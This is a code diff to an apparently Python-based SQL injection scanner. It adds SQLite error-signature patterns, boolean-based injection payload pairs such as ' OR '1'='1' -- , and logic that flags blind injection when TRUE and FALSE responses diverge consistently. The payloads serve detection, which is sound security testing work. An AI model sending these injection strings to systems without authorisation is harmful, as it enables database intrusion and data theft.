@@ -60,8 +60,9 @@ _DB_ERRORS: dict[str, list[str]] = {
     ],
     "SQLite": [
         r"SQLite/JDBCDriver", r"SQLite\.Exception", r"System\.Data\.SQLite\.SQLiteException",
-        r"Warning.*sqlite_", r"\bsqlite3\.OperationalError\b", r"SQLITE_ERROR",
-        r"unrecognized token:",
+        r"Warning.*sqlite_", r"\bsqlite3?\.OperationalError\b", r"\bSQLITE_ERROR\b",
+        r"unrecognized token:", r"sqlite::memory:", r'near\s+"[^"]{0,40}":\s*syntax error',
+        r"\bsqlite\b[^\n]{0,40}\berror\b",
     ],
 }
 _DB_ERRORS_COMPILED = {db: [re.compile(p, re.I) for p in pats] for db, pats in _DB_ERRORS.items()}
@@ -80,6 +81,9 @@ BOOLEAN_PAIRS = [
     (" AND 1=1", " AND 1=2"),
     (" AND 1=1-- -", " AND 1=2-- -"),
     ('" AND "1"="1', '" AND "1"="2'),
+    ("' OR '1'='1' -- ", "' OR '1'='2' -- "),
+    ("' OR 1=1 -- ", "' OR 1=2 -- "),
+    ("' OR '1'='1' -- ", "' AND '1'='2' -- "),
 ]
 
 SAFE_MAX_SLEEP = 5          # never ask the DB to sleep longer than this (seconds)
@@ -284,6 +288,14 @@ def detect_boolean(send, t: Target, baseline: Resp, *, verify=False, timeout=15)
     hits = 0
     first_evidence = ""
     first_payload = ""
+    # Secondary pattern: the application may expand the result set for TRUE
+    # (e.g. `' OR '1'='1' -- `) instead of matching the benign baseline. Accept
+    # that only when two independent TRUE/FALSE pairs agree on both responses.
+    alt_hits = 0
+    alt_true: Resp | None = None
+    alt_false: Resp | None = None
+    alt_evidence = ""
+    alt_payload = ""
     for true_p, false_p in BOOLEAN_PAIRS:
         pt, dt = _mutate(t, true_p)
         rt = send(t.method, t.url, params=pt, data=dt, headers=t.headers,
@@ -300,6 +312,20 @@ def detect_boolean(send, t: Target, baseline: Resp, *, verify=False, timeout=15)
                 first_payload = f"{true_p}  /  {false_p}"
                 first_evidence = (f"TRUE (len {rt.length}, {rt.status}) matched baseline "
                                   f"(len {baseline.length}); FALSE (len {rf.length}, {rf.status}) diverged.")
+        elif (rt.status < 500 and rf.status < 500 and _differs(rt, rf)):
+            if alt_true is None:
+                alt_true, alt_false = rt, rf
+                alt_hits = 1
+                alt_payload = f"{true_p}  /  {false_p}"
+                alt_evidence = (f"TRUE payload (len {rt.length}, {rt.status}) and FALSE payload "
+                                f"(len {rf.length}, {rf.status}) diverged consistently.")
+            elif (not _differs(rt, alt_true)) and (not _differs(rf, alt_false)):
+                alt_hits += 1
+    if hits == 0 and alt_hits >= 2:
+        hits = alt_hits
+        first_payload = alt_payload
+        first_evidence = (f"{alt_evidence} Replicated across {alt_hits} independent TRUE/FALSE "
+                          "payload pairs.")
     if hits:
         conf = "high" if hits >= 2 else "needs-validation"
         return [_finding(t, "Boolean-based blind", first_payload, first_evidence, confidence=conf)]
